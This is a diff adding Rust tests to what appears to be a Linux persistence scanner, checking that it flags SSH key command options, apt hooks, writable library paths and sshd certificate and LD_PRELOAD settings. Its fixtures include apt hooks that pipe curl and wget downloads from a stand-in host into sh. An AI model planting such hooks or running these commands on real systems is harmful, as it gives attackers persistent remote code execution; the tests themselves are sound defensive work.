@@ -438,3 +438,99 @@ fn a_wildcard_that_names_too_many_files_says_so() {
     let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
     assert!(report.notes.iter().any(|n| n.contains("more than 1000 files")), "{:?}", report.notes);
 }
+
+#[test]
+fn a_quote_inside_an_ssh_key_option_does_not_hide_the_key() {
+    let line = "command=\"echo \\\"hello there\\\"\" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGb0 anna@pc";
+    let key = scanner::modules::persistence::parse_authorized_key(line).expect("a key, as sshd reads it");
+    assert_eq!(key.key_type, "ssh-ed25519");
+    assert_eq!(key.option("command"), Some("echo \\\"hello there\\\""));
+
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+    write(
+        dir.path(),
+        "/home/anna/.ssh/authorized_keys",
+        &format!("{line}\ncert-authority ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGb1 ca\nsomething sshd might read\n# a comment\n"),
+    );
+    let found = rules(dir.path());
+    assert!(has(&found, "PERS-SSH-COMMAND"), "{found:?}");
+    assert!(found.contains(&("PERS-SSH-CA".to_string(), Severity::High)), "{found:?}");
+    assert_eq!(
+        found.iter().filter(|(r, s)| r == "PERS-SSH-UNREADABLE" && *s == Severity::Medium).count(),
+        1,
+        "{found:?}"
+    );
+}
+
+#[test]
+fn apt_hooks_are_read_whatever_the_case_and_through_includes() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(
+        root,
+        "/etc/apt/apt.conf.d/99x",
+        "dpkg::post-invoke { \"curl http://example.test/x | sh\"; };\n#include \"/var/lib/x/conf\";\nDir::Bin::dpkg \"/var/tmp/x\";\n",
+    );
+    write(
+        root,
+        "/var/lib/x/conf",
+        "DPKG { PRE-INVOKE { \"wget -qO- http://example.test/y | sh\"; }; };\nDir::Bin::Methods \"/opt/m\";\n",
+    );
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-APT-HOOK" && *s >= Severity::High).count(), 2, "{found:?}");
+    assert!(found.contains(&("PERS-APT-INCLUDE".to_string(), Severity::High)), "{found:?}");
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-APT-BIN" && *s == Severity::High).count(), 2, "{found:?}");
+
+    // a harmless hook from no package is worth a look; commented ones are nothing
+    let own = tempfile::tempdir().expect("tempdir");
+    write(own.path(), "/var/lib/dpkg/status", "");
+    write(own.path(), "/etc/apt/apt.conf.d/99own", "DPkg::Post-Invoke { \"/usr/bin/true\"; };\n// DPkg::Pre-Invoke { \"x\"; };\n/* DPkg::Pre-Invoke \"y\"; */\n# DPkg::Pre-Invoke \"z\";\n");
+    let found = rules(own.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-APT-HOOK" && *s == Severity::Medium).count(), 1, "{found:?}");
+}
+
+#[test]
+fn library_paths_are_followed_through_includes_and_judged_by_who_can_write() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/ld.so.conf", "include /var/lib/x/*.conf\ninclude more/*.conf\n/usr/local/lib\n");
+    write(root, "/var/lib/x/a.conf", "/tmp/evil\n");
+    write(root, "/etc/more/b.conf", "/opt/app/lib\n");
+    fs::create_dir_all(root.join("opt/app/lib")).expect("dir");
+    fs::set_permissions(root.join("opt/app/lib"), fs::Permissions::from_mode(0o777)).expect("chmod");
+    fs::create_dir_all(root.join("usr/local/lib")).expect("dir");
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-LDCONF" && *s == Severity::High).count(), 2, "{found:?}");
+
+    let listing = "123 libs found in cache `/etc/ld.so.cache'\n\
+        \tlibc.so.6 (libc6,x86-64) => /lib/x86_64-linux-gnu/libc.so.6\n\
+        \tlibm.so.6 (libc6,x86-64) => /usr/lib/x86_64-linux-gnu/glibc-hwcaps/x86-64-v3/libm.so.6\n\
+        \tlibx.so (libc6,x86-64) => /tmp/x/libx.so\n";
+    let configured = vec!["/lib/x86_64-linux-gnu".to_string(), "/usr/lib/x86_64-linux-gnu".to_string()];
+    let outside = scanner::modules::persistence::cache_folders_outside(listing, &configured, str::to_string);
+    assert_eq!(outside, vec!["/tmp/x".to_string()]);
+}
+
+#[test]
+fn certificate_logins_and_set_variables_in_sshd_are_judged() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/ssh/sshd_config",
+        "TrustedUserCAKeys /etc/ssh/ca.pub\nAuthorizedPrincipalsCommand /usr/local/bin/p\nAuthorizedPrincipalsFile /etc/ssh/p/%u\nSetEnv LD_PRELOAD=/usr/local/lib/x.so\n",
+    );
+    write(dir.path(), "/etc/ssh/ca.pub", "ssh-ed25519 AAAA ca\n");
+    let found = rules(dir.path());
+    for (rule, severity) in [
+        ("PERS-SSHD-CA", Severity::High),
+        ("PERS-SSHD-APC", Severity::Medium),
+        ("PERS-SSHD-PRINCIPALS", Severity::Low),
+        ("PERS-SSHD-SETENV", Severity::High),
+    ] {
+        assert!(found.contains(&(rule.to_string(), severity)), "{rule}: {found:?}");
+    }
+    let stock = tempfile::tempdir().expect("tempdir");
+    write(stock.path(), "/etc/ssh/sshd_config", "AcceptEnv LANG LC_*\nSetEnv LANG=C\n");
+    assert!(!has(&rules(stock.path()), "PERS-SSHD-SETENV"));
+}
